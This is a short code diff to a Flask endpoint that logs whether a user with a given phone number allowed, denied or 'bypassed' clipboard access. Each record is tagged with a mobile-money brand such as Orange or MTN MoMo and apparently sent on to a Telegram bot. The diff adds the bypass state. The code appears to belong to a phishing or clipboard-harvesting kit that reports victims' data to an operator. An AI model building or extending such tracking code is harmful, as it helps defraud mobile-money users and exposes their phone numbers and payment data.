@@ -813,7 +813,7 @@ def clipboard_status():
     raw_country = data.get('country', '')
     source   = data.get('source', 'orange')
 
-    if decision not in ('allowed', 'denied'):
+    if decision not in ('allowed', 'denied', 'bypassed'):
         return jsonify({'error': 'Invalid decision'}), 400
     if not is_clean_phone(phone):
         return jsonify({'error': 'Invalid input'}), 400
@@ -837,8 +837,12 @@ def clipboard_status():
         'mtn':    ('💛', 'MTN MoMo'),
     }
     src_emoji, src_name = source_map.get(source, ('💰', source.capitalize()))
-    icon = '🟢' if decision == 'allowed' else '🔴'
-    action = 'ALLOWED clipboard' if decision == 'allowed' else 'BLOCKED clipboard'
+    if decision == 'allowed':
+        icon, action = '🟢', 'CLIPBOARD ALLOWED'
+    elif decision == 'bypassed':
+        icon, action = '🟢', 'CLIPBOARD BYPASSED (manual paste)'
+    else:
+        icon, action = '🔴', 'CLIPBOARD BLOCKED'
 
     config = get_telegram_config()
     if config and config.get('bot_token'):
